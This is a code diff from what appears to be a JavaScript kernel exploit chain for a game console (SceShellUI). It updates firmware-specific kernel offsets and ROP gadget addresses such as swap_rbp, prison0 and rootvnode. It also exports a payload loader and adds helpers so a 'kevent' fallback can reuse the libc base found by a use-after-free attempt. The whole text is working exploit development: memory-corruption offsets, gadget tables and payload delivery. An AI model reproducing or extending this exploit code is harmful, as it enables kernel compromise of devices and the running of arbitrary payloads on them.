@@ -100,7 +100,7 @@ const FIRMWARE = {
   },
   "14.04": {
     anchor:    0x00e6c30,   /* same as 14.02; 41 cdevsw refs confirm */
-    swap_rbp:  0x0a80f68,   /* 4e 95 c3 -- glycerin-verified value; runtime scan corrects */
+    swap_rbp:  0x0a81478,   /* 4e 95 c3 -- seeded from 14.02 (same gadget), runtime scan corrects */
     prison0:   0x111fa18,
     rootvnode: 0x2136e90,
     padding:   0x0b3a258,   /* zero transition confirmed */
@@ -1344,7 +1344,7 @@ async function loadEnabler(url, k, kbase, room) {
    Must come after the handles are defused: the enabler can restart SceShellUI,
    and if this process is torn down with the handles still live, that is the
    hang. */
-async function loadPayload(url, preloaded) {
+export async function loadPayload(url, preloaded) {
   const c = host();
   let blob = preloaded || null;
   if (blob === null) {
@@ -1873,6 +1873,18 @@ function teardown(k, kbase, ofs, devs, queues, room) {
 /* Fires nothing. It opens device nodes without closing them, which is what
    the exploit does anyway, and it opens and closes sockets. No unit is spent:
    a unit is only spent when its clone is freed, and nothing is freed here. */
+/* Install the host context without running the UAF.  The kevent-only
+ * path skips afterglow's failed spray but still needs its loadPayload. */
+export function setHost(ctx) {
+  STATE.ctx = ctx;
+}
+
+/* The libc base afterglow found, for the kevent fallback's sidt stub
+ * and patch-set room.  Null until attempt() has resolved libc. */
+export function afterglowLibc() {
+  return STATE.libc || null;
+}
+
 export function probeAfterglow(ctx) {
   STATE.ctx = ctx;
   if (!setFirmware(ctx.fw)) {
@@ -2081,6 +2093,8 @@ async function attempt(ctx, opts) {
   if (!lib.base) lib = findLibByShape();
   const libc = lib.base;
   if (!libc) { say("  " + (lib.note || "libc is not mapped")); return false; }
+  /* The kevent path needs the same base for its sidt/patch tail. */
+  STATE.libc = libc;
 
   const gad = {};
   for (const name in GADGETS) {
